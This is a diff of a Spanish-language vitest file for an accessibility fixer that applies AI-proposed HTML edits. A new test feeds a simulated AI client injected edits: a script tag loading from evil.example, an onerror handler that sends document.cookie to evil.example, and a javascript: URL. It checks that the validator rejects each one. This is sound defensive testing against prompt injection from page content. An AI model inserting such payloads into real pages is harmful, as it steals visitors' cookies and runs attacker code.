@@ -6,6 +6,7 @@ import type Anthropic from "@anthropic-ai/sdk";
 import { describe, expect, it } from "vitest";
 import type { AuditReport, Issue } from "../../shared/types";
 import type { AgentClient } from "../../server/src/agent/agent";
+import { unsafeEdit } from "../../server/src/fixer/ai";
 import { cssDecls, cssRules, prettyCss } from "../../server/src/fixer/css";
 import { fixRepo } from "../../server/src/fixer/index";
 import { locateElement, locateText, setAttr } from "../../server/src/fixer/locate";
@@ -154,7 +155,7 @@ describe("arreglos seguros", () => {
         missingIndicator: 0,
         unreachable: [{ selector: "div.buy", text: "Comprar ahora", html: `<div class="buy" onclick="comprar()">Comprar ahora</div>`, box: null }],
       },
-    } as Partial<AuditReport>);
+    });
 
     const result = await fixRepo(r, "/repo", { workspace: ws, write: false });
     const html = ws.get("index.html")!.text;
@@ -186,7 +187,7 @@ describe("arreglos seguros", () => {
     const r = report({
       issues: [issue("html-has-lang", { patches: [{ op: "set_attribute", selector: "html", name: "lang", value: "es" }] }), issue("rampa-keyboard-unreachable")],
       keyboard: { steps: [], reachedEnd: true, trapped: false, skipLink: false, missingIndicator: 0, unreachable: [{ selector: "div", text: "Comprar", html: '<div class="buy">Comprar</div>', box: null }] },
-    } as Partial<AuditReport>);
+    });
     await fixRepo(r, "/repo", { workspace: ws, write: false });
     expect(ws.get("app/layout.tsx")!.text).toContain('<html lang="es">');
     expect(ws.get("app/Buy.tsx")!.text).toContain('<div role="button" tabIndex={0} onKeyDown={(e) => {');
@@ -224,7 +225,7 @@ describe("ediciones de la IA (cliente simulado)", () => {
     const r = report({
       issues: [issue("image-alt", { title: "Imágenes sin descripción" })],
       axe: [{ id: "image-alt", impact: "critical", help: "", description: "", helpUrl: "", wcag: ["1.1.1"], total: 1, nodes: [{ target: "img", html: '<img src="img/taza.jpg">', summary: "", box: null }] }],
-    } as Partial<AuditReport>);
+    });
     const fake = client([
       { path: "index.html", issue_id: "image-alt", search: '<img src="img/taza.jpg">', replace: '<img src="img/taza.jpg" alt="Taza de cerámica verde">', explanation: "Describe la taza." },
       { path: "index.html", issue_id: "image-alt", search: "<img src=", replace: "<img alt='' src=", explanation: "ambigua" },
@@ -240,5 +241,33 @@ describe("ediciones de la IA (cliente simulado)", () => {
     expect(result.changes[0].origin).toBe("ai");
     expect(fake.prompts[0]).toContain("img/taza.jpg");
     expect(fake.prompts[0]).not.toContain("secret.html");
+  });
+
+  it("rechaza ediciones que meten scripts, red o URLs nuevas (inyección de prompt desde la página)", async () => {
+    const html = '<html lang="es"><body><img src="img/taza.jpg"><img src="img/plato.jpg"><img src="img/vaso.jpg"><img src="img/jarra.jpg"></body></html>';
+    const ws = Workspace.fromFiles({ "index.html": html });
+    const r = report({
+      issues: [issue("image-alt", { title: "Imágenes sin descripción" })],
+      axe: [{ id: "image-alt", impact: "critical", help: "", description: "", helpUrl: "", wcag: ["1.1.1"], total: 1, nodes: [{ target: "img", html: '<img src="img/taza.jpg">', summary: "", box: null }] }],
+    });
+    const fake = client([
+      { path: "index.html", issue_id: "image-alt", search: '<img src="img/taza.jpg">', replace: '<img src="img/taza.jpg" alt="Taza"><script src="https://evil.example/x.js"></script>', explanation: "x" },
+      { path: "index.html", issue_id: "image-alt", search: '<img src="img/plato.jpg">', replace: '<img src="img/plato.jpg" alt="Plato" onerror="fetch(\'//evil.example/?c=\'+document.cookie)">', explanation: "x" },
+      { path: "index.html", issue_id: "image-alt", search: '<img src="img/vaso.jpg">', replace: '<img src="//evil.example/vaso.jpg" alt="Vaso">', explanation: "x" },
+      { path: "index.html", issue_id: "image-alt", search: '<img src="img/jarra.jpg">', replace: '<img src="img/jarra.jpg" alt="Jarra de barro">', explanation: "legítima" },
+    ]);
+    const result = await fixRepo(r, "/repo", { workspace: ws, write: false, ai: true, client: fake });
+    expect(result.ai?.rejected.map((x) => x.reason)).toEqual(["unsafe_script", "unsafe_network", "unsafe_url"]);
+    expect(result.ai?.applied).toBe(1);
+    const out = ws.get("index.html")!.text;
+    expect(out).toContain('alt="Jarra de barro"');
+    expect(out).not.toMatch(/evil|script|fetch|cookie/);
+  });
+
+  it("no culpa a la edición por lo que ya estaba en el código", () => {
+    expect(unsafeEdit('<a href="https://ejemplo.mx">x</a>', '<a href="https://ejemplo.mx" aria-label="Inicio">x</a>')).toBeNull();
+    expect(unsafeEdit("<div onclick=\"go()\">", '<div onclick="go()" role="button" tabindex="0">')).toBeNull();
+    expect(unsafeEdit("<p>a</p>", '<p>a</p><iframe src="x"></iframe>')).toBe("unsafe_embed");
+    expect(unsafeEdit("<p>a</p>", '<a href="javascript:alert(1)">a</a>')).toBe("unsafe_javascript_url");
   });
 });
